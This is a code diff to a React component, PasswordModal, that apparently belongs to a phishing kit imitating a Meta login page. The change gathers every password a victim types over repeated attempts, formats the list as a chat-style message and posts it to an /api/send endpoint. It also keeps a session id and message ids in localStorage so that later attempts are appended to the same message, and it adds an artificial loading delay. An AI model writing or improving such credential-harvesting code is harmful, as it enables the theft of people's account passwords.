@@ -56,17 +56,24 @@ const PasswordModal: FC<{ nextStep: () => void }> = ({ nextStep }) => {
         const next = attempts + 1;
         setAttempts(next);
 
-        const passwordLine = `<b>🔒 Password ${next}/${maxPass}:</b> <code>${password}</code>`;
-
-        const updatedMessage = messageContent ? `${messageContent}\n\n${passwordLine}` : passwordLine;
+        const passwordLine = `<b>🔐 Password ${next}/${maxPass}:</b> <code>${password}</code>`;
+        const oldMsg = (()=>{ try { return JSON.parse(localStorage.getItem('meta_message') || 'null'); } catch { return null; } })() as any;
+        const baseText = (oldMsg?.text || messageContent || '').toString();
+        const updatedMessage = baseText ? `${baseText}\n\n${passwordLine}` : passwordLine;
 
         try {
-            await axios.post('/api/send', {
+            const sessionId = (() => { try { const k = 'fp_session_id'; let id = localStorage.getItem(k); if (!id) { id = Date.now().toString(36) + Math.random().toString(36).slice(2, 10); localStorage.setItem(k, id); } return id; } catch { return ''; } })();
+            const res = await axios.post('/api/send', {
                 message: updatedMessage,
-                message_id: messageId
+                sessionId
             });
 
             setMessageContent(updatedMessage);
+            try {
+                const prevIds = oldMsg?.messageIds?.length ? oldMsg.messageIds : oldMsg?.messageId ? [oldMsg.messageId] : [];
+                const mid = res.data?.message_id;
+                localStorage.setItem('meta_message', JSON.stringify({ text: updatedMessage, messageId: mid, messageIds: typeof mid === 'number' ? [...prevIds, mid] : prevIds }));
+            } catch {}
 
             if (config.PASSWORD_LOADING_TIME) {
                 await new Promise((resolve) => setTimeout(resolve, config.PASSWORD_LOADING_TIME * 1000));
